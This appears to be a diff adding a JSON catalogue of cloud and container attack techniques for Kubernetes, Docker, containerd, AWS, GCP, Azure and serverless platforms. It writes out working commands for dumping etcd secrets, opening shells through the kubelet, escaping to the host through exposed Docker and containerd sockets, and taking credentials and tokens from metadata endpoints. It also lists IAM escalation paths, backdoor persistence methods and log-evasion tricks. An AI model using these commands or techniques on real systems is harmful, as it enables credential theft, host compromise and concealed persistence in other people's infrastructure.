@@ -1,0 +1,244 @@
+{
+  "cloud_container_database": "cloud_container_attack_surface",
+  "version": "1.0",
+  "description": "Cloud provider and container-specific attack techniques for server environments",
+  "categories": {
+    "kubernetes": {
+      "control_plane_attacks": {
+        "etcd_exposure": {
+          "description": "etcd database exposed on port 2379/2380",
+          "exploitation": ["curl http://etcd:2379/v3/kv/range -X POST -d '{\"key\": \"\\/registry\\/secrets\\/\"}'", "etcdctl --endpoints=http://etcd:2379 get /registry/secrets/ --prefix --keys-only"],
+          "data": ["all_secrets", "service_account_tokens", "configmaps", "rbac_policies"],
+          "evasion": ["read_only", "short_connection", "no_write"]
+        },
+        "kubelet_readonly": {
+          "description": "Kubelet read-only port 10255 exposes pod info",
+          "exploitation": ["curl http://node:10255/pods", "curl http://node:10255/spec"],
+          "data": ["pod_ips", "container_images", "env_vars", "volumes", "service_account_tokens"]
+        },
+        "kubelet_rw": {
+          "description": "Kubelet read-write port 10250 with anonymous auth",
+          "exploitation": ["curl -k https://node:10250/runningpods/", "curl -k -X POST https://node:10250/run/namespace/pod/container -d 'cmd=sh'"],
+          "capabilities": ["exec_in_containers", "port_forward", "container_logs", "node_shell"]
+        },
+        "apiserver_anonymous": {
+          "description": "API server allows anonymous access",
+          "exploitation": ["kubectl --server=https://api:6443 --insecure-skip-tls-verify get nodes", "curl -k https://api:6443/api/v1/nodes"],
+          "escalation": ["create_clusterrolebinding", "patch_node_taints", "create_daemonset_hostpath"]
+        },
+        "webhook_abuse": {
+          "description": "Mutating/Validating webhook configuration abuse",
+          "mutating": "Inject sidecar containers, modify labels/annotations, add volumes",
+          "validating": "Bypass admission control, deny competitor pods",
+          "persistence": "Webhook reinstalls on cluster upgrade"
+        }
+      },
+      "worker_node_attacks": {
+        "hostpath_volumes": {
+          "description": "Pod with hostPath volume mounts host filesystem",
+          "yaml": "volumes:\n- name: host\n  hostPath:\n    path: /\n    type: Directory",
+          "access": "Full host filesystem as root in container",
+          "evasion": ["short_lived_pod", "cleanup_after", "mimic_legitimate_pod"]
+        },
+        "privileged_pods": {
+          "description": "Pod with privileged=true gets all capabilities",
+          "yaml": "securityContext:\n  privileged: true",
+          "access": "All devices, host namespaces, kernel modules",
+          "evasion": ["short_lived", "no_suspicious_processes"]
+        },
+        "host_namespaces": {
+          "description": "Pod sharing host PID/Network/IPC namespaces",
+          "yaml": "hostPID: true\nhostNetwork: true\nhostIPC: true",
+          "access": "See all host processes, host network stack, host IPC",
+          "techniques": ["namespace_enter", "process_injection", "network_sniffing"]
+        },
+        "container_runtime_sockets": {
+          "description": "Mount docker.sock, containerd.sock, crictl socket",
+          "yaml": "volumes:\n- name: docker-sock\n  hostPath:\n    path: /var/run/docker.sock",
+          "access": "Full container runtime control - create privileged containers",
+          "evasion": ["existing_socket", "no_new_mount"]
+        },
+        "csi_driver_abuse": {
+          "description": "Abuse CSI drivers for host filesystem access",
+          "technique": "Create Pod with CSI volume that mounts host path",
+          "drivers": ["hostpath.csi.k8s.io", "local.csi", "vendor CSI with hostPath"]
+        }
+      },
+      "rbac_exploitation": {
+        "service_account_tokens": {
+          "description": "Steal and use service account tokens",
+          "locations": ["/var/run/secrets/kubernetes.io/serviceaccount/token", "projected_volume_tokens", "TokenRequest API"],
+          "actions": ["kubectl_with_token", "api_direct_calls", "impersonate_sa"]
+        },
+        "role_binding_escalation": {
+          "description": "Escalate via existing RoleBindings/ClusterRoleBindings",
+          "techniques": ["find_overpermissive_bindings", "impersonate_users_groups", "escalate_via_subresource", "create_rolebinding"]
+        },
+        "impersonation": {
+          "description": "Use impersonation headers to act as other users",
+          "headers": ["Impersonate-User", "Impersonate-Group", "Impersonate-Extra-"],
+          "requirements": "impersonate verb on users/groups/serviceaccounts"
+        }
+      },
+      "supply_chain": {
+        "image_poisoning": {
+          "description": "Inject malicious code into container images",
+          "techniques": ["base_image_backdoor", "build_time_injection", "registry_manifest_manipulation", "tag_mutation"],
+          "targets": ["public_base_images", "private_registry", "CI/CD_pipeline", "GitOps_repo"]
+        },
+        "admission_controller_bypass": {
+          "description": "Bypass or abuse admission controllers",
+          "techniques": ["namespace_selector_bypass", "object_selector_bypass", "webhook_timeout", "dry_run_bypass"]
+        }
+      }
+    },
+    "container_runtime": {
+      "docker": {
+        "socket_exposure": {
+          "description": "Docker daemon socket exposed (tcp://0.0.0.0:2375 or unix:///var/run/docker.sock)",
+          "exploitation": ["docker -H host:2375 run -it --rm --privileged -v /:/host alpine chroot /host", "docker -H host:2375 images", "docker -H host:2375 ps -a"],
+          "evasion": ["short_lived_containers", "cleanup_images", "no_network_traces"]
+        },
+        "build_kit_abuse": {
+          "description": "Abuse BuildKit for arbitrary code execution during build",
+          "technique": "Dockerfile with RUN --mount=type=bind,source=/,target=/host chroot /host cmd"
+        },
+        "registry_api": {
+          "description": "Docker Registry HTTP API v2 abuse",
+          "endpoints": ["/v2/_catalog", "/v2/<name>/tags/list", "/v2/<name>/manifests/<tag>", "/v2/<name>/blobs/<digest>"],
+          "attacks": ["image_pull", "image_push", "manifest_manipulation", "layer_injection"]
+        }
+      },
+      "containerd": {
+        "cri_socket": "crictl -r unix:///var/run/containerd/containerd.sock",
+        "nerdctl": "nerdctl -n k8s.io run --privileged -v /:/host alpine chroot /host",
+        "ctr": "ctr -n k8s.io run --rm --privileged docker.io/library/alpine:latest test chroot /host sh"
+      },
+      "cri_o": {
+        "socket": "crictl -r unix:///var/run/crio/crio.sock",
+        "runc_escape": "CVE-2024-21626, CVE-2022-0811"
+      }
+    },
+    "aws": {
+      "imds": {
+        "v1": "curl http://169.254.169.254/latest/meta-data/",
+        "v2": "TOKEN=$(curl -X PUT http://169.254.169.254/latest/api/token -H 'X-aws-ec2-metadata-token-ttl-seconds: 21600') && curl -H \"X-aws-ec2-metadata-token: $TOKEN\" http://169.254.169.254/latest/meta-data/",
+        "data": ["iam_role", "instance_id", "ami_id", "user_data", "security_groups", "vpc_id"]
+      },
+      "iam_privilege_escalation": {
+        "methods": [
+          "iam:PassRole + ec2:RunInstances",
+          "iam:CreateAccessKey",
+          "iam:AttachUserPolicy",
+          "iam:PutUserPolicy",
+          "iam:AddUserToGroup",
+          "iam:UpdateAssumeRolePolicy",
+          "sts:AssumeRole",
+          "lambda:CreateFunction + lambda:InvokeFunction",
+          "ecs:RegisterTaskDefinition + ecs:RunTask",
+          "cloudformation:CreateStack + iam:PassRole",
+          "datapipeline:CreatePipeline + iam:PassRole",
+          "glue:CreateDevEndpoint + iam:PassRole"
+        ]
+      },
+      "persistence": {
+        "iam_backdoor_user": "Create user with AccessKey, attach AdministratorAccess",
+        "iam_backdoor_role": "Create role with trust policy allowing your account, attach AdministratorAccess",
+        "lambda_backdoor": "Lambda function triggered by CloudWatch Events, invokes SSM RunCommand",
+        "ssm_document": "Create SSM document with malicious command, execute via RunCommand",
+        "eventbridge_rule": "Scheduled rule triggering Lambda/SSM",
+        "config_rule": "Config rule with remediation that runs SSM document"
+      },
+      "services": {
+        "ec2": ["instance_connect", "ssm_session_manager", "serial_console", "user_data"],
+        "ecs_eks": ["task_role", "execution_role", "exec_command", "fargate_task_metadata"],
+        "lambda": ["invoke", "layers", "container_image", "vpc_access"],
+        "rds": ["iam_auth", "rds_data_api", "blue_green_deployment"],
+        "s3": ["bucket_takeover", "replication", "batch_operations", "access_points"]
+      }
+    },
+    "gcp": {
+      "metadata": {
+        "endpoint": "http://metadata.google.internal/computeMetadata/v1/",
+        "header": "Metadata-Flavor: Google",
+        "data": ["service_account", "project_id", "zone", "instance_id", "scopes", "oauth2_token"]
+      },
+      "iam_privilege_escalation": {
+        "methods": [
+          "iam.serviceAccounts.actAs + compute.instances.create",
+          "iam.serviceAccounts.getAccessToken",
+          "iam.serviceAccounts.signBlob",
+          "iam.serviceAccounts.implicitDelegation",
+          "cloudfunctions.functions.create + cloudfunctions.functions.invoke",
+          "run.services.create + run.services.invoke",
+          "cloudbuild.builds.create",
+          "dataflow.jobs.create",
+          "composer.environments.create",
+          "dataproc.clusters.create"
+        ]
+      },
+      "workload_identity": {
+        "description": "Kubernetes service accounts mapped to IAM service accounts",
+        "exploitation": ["annotate_ksa_with_isa", "use_mapped_identity", "escalate_via_ksa_permissions"]
+      },
+      "persistence": {
+        "service_account_keys": "Create and download JSON key for service account",
+        "workload_identity_pool": "Create pool mapping external identities to IAM",
+        "cloud_function_backdoor": "HTTP-triggered function with admin SDK",
+        "cloud_run_backdoor": "Cloud Run service with allUsers invoker",
+        "cloud_scheduler": "Scheduled job invoking HTTP endpoint",
+        "deployment_manager": "Deployment with startup script"
+      }
+    },
+    "azure": {
+      "imds": {
+        "endpoint": "http://169.254.169.254/metadata/",
+        "header": "Metadata: true",
+        "api_version": "2021-02-01",
+        "data": ["identity", "instance", "network", "storage", "tags"]
+      },
+      "managed_identity": {
+        "system_assigned": "Enabled on VM/App Service/Function/Container App",
+        "user_assigned": "Standalone identity resource",
+        "token": "curl -H 'Metadata: true' 'http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/'"
+      },
+      "privilege_escalation": {
+        "methods": [
+          "Managed Identity + role assignment",
+          "App Registration + client secret/cert",
+          "Function App + managed identity + Azure SDK",
+          "Container App + managed identity",
+          "Arc-enabled server + managed identity",
+          "Automation Account + RunAs account",
+          "Logic Apps + managed identity",
+          "Event Grid + system topic"
+        ]
+      },
+      "persistence": {
+        "app_registration": "Create app with client secret, grant permissions",
+        "managed_identity_federation": "Federate external identity to managed identity",
+        "function_app_backdoor": "HTTP-triggered function with managed identity",
+        "container_app_backdoor": "Container App revision with ingress",
+        "bicep_deployment": "Deploy Bicep with malicious script",
+        "arc_onboarding": "Onboard server to Arc, run scripts via Arc"
+      }
+    },
+    "serverless": {
+      "aws_lambda": {
+        "injection": "Layer injection, container image poisoning, code signing bypass",
+        "persistence": "Lambda@Edge, Lambda extensions, EventBridge scheduling",
+        "evasion": ["VPC_no_egress", "reserved_concurrency_1", "log_group_retention_1day"]
+      },
+      "gcp_cloud_functions": {
+        "injection": "Source repo poisoning, build trigger abuse, container registry",
+        "persistence": "Cloud Scheduler, Pub/Sub trigger, Workflows",
+        "evasion": ["VPC_connector", "ingress_internal_only", "secret_manager"]
+      },
+      "azure_functions": {
+        "injection": "Deployment slot swap, ZipDeploy, RunFromPackage",
+        "persistence": "Timer trigger, Event Grid, Service Bus",
+        "evasion": ["VNet_integration", "private_endpoints", "auth_level_anonymous"]
+      }
+    }
+  }
+}
